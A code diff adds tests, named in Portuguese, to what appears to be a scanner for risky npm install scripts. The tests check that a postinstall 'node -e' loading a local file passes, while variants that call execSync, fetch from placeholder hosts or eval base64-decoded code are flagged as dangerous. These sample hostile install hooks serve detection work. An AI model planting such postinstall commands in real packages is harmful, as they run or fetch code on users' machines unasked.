@@ -177,3 +177,22 @@ test("script de instalação que executa arquivo perigoso: ALTO", () => {
   const r = buildReport(base({ findings: [{ rule: "opaque-install-file", file: "install.sh" }, { rule: "install-file-dangerous", file: "install.sh" }] }));
   assert.equal(r.level, "ALTO");
 });
+
+test("node -e que só carrega um arquivo local (core-js) não é comando perigoso", () => {
+  const meta = { ...base().meta, scripts: { postinstall: `node -e "try{require('./postinstall')}catch(e){}"` } };
+  const r = buildReport(base({ meta }));
+  assert.ok(ids(r).includes("install-script"));
+  assert.ok(!ids(r).includes("install-script-dangerous"));
+});
+
+test("node -e que baixa, decodifica ou executa algo continua perigoso", () => {
+  for (const postinstall of [
+    `node -e "require('child_process').execSync('id')"`,
+    `node -e "require('https').get('https://x.invalid/p')"`,
+    `node -e "eval(Buffer.from('aWQ=','base64').toString())"`,
+    `node --eval "fetch('http://x.invalid')"`,
+  ]) {
+    const meta = { ...base().meta, scripts: { postinstall } };
+    assert.ok(ids(buildReport(base({ meta }))).includes("install-script-dangerous"), postinstall);
+  }
+});
